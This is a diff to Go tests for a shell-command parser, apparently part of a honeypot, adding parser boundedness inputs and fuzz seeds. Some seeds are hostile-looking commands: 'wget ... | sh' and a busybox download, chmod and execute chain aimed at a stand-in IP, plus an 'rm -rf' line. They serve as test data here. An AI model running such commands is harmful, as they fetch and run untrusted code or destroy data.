@@ -7,6 +7,7 @@ import (
 	"time"
 
 	"github.com/harperaa/gideon/v3/internal/persona"
+	"github.com/harperaa/gideon/v3/internal/shell/shelltest"
 	"github.com/stretchr/testify/assert"
 	"github.com/stretchr/testify/require"
 )
@@ -267,7 +268,8 @@ func TestVolatile(t *testing.T) {
 
 // Reading is linear and bounded, whatever the client sends.
 func TestParse_Bounded(t *testing.T) {
-	for _, part := range []string{"$(", "`", "'", `"`, `\`, ";", "|", "&", ">", "<", "(", ")", "#", "a ", "~", "\x00", "\n", "a=", "sudo "} {
+	for _, part := range []string{"$(", "`", "'", `"`, `\`, ";", "|", "&", ">", "<", "(", ")", "#", "a ", "~", "\x00", "\n", "a=", "sudo ",
+		"if a; then ", "for i in a b; do ", "{ ", "$((", "while :; do :; done;", "case a in a) ", "wget http://192.0.2.10/a;"} {
 		started := time.Now()
 		command := Parse(strings.Repeat(part, 1<<20))
 		assert.LessOrEqual(t, len(command.segments), maxSegments+1, "%q", part)
@@ -289,13 +291,25 @@ func TestParse_Bounded(t *testing.T) {
 
 func FuzzParse(f *testing.F) {
 	for _, seed := range []string{"ls -la", "a $(b `c`) > d", `"a\"`, "'", "2>&1", "&>", "[", "curl [", "wget http://[::1",
-		"{ (} ) } > f", "( { a; ) } | b", "cat <<A <<-B\nx\nA\n\tB\nls", "a >&2 &>> b >| c", "echo a > /tmp/a; cat /tmp/a", "if { fi } done"} {
+		"{ (} ) } > f", "( { a; ) } | b", "cat <<A <<-B\nx\nA\n\tB\nls", "a >&2 &>> b >| c", "echo a > /tmp/a; cat /tmp/a", "if { fi } done",
+		"wget -qO- 192.0.2.10/a | sh; wget -P /tmp -nv http://192.0.2.10/b?c", "busybox wget http://192.0.2.10/a -O /tmp/a && chmod u+x /tmp/a && /tmp/a",
+		"for i in 1 2; do curl -o $i http://a.example/$i || continue; done", "x=$((1+2*(3-4)/5%6)); [ $x -gt 1 -o ! -f a ] && echo ${x:-y}",
+		"case $a in [!a-c]*|\\*) mkdir -p a/b;; esac; ls -la /tmp; mv a b; cp b c", "until read a b < /proc/mounts; do break 2; done & [[ a =~ b ]]",
+		"sh -c 'eval \"echo $(whoami)\"' 2>&1 | while read l; do printf '%s\\n' \"$l\"; done", "rm -rf /tmp/* ~/.x; umask 077; export A=1; exit 3"} {
+		f.Add(seed)
+	}
+	for _, seed := range shelltest.Chain() {
 		f.Add(seed)
 	}
 	f.Fuzz(func(_ *testing.T, input string) {
 		command := Parse(input)
 		files, _ := testFiles()
 		s := fileSession(files, "root")
+		command.Prose(input)
+		command.Downloads()
+		ResultOf(command, input)
+		s.Complete(command, input)
+		fileSession(files, "admin").Static(command, testTime)
 		s.Observe(command, "", testTime)
 		s.UsesFile(command)
 		command.Silent()
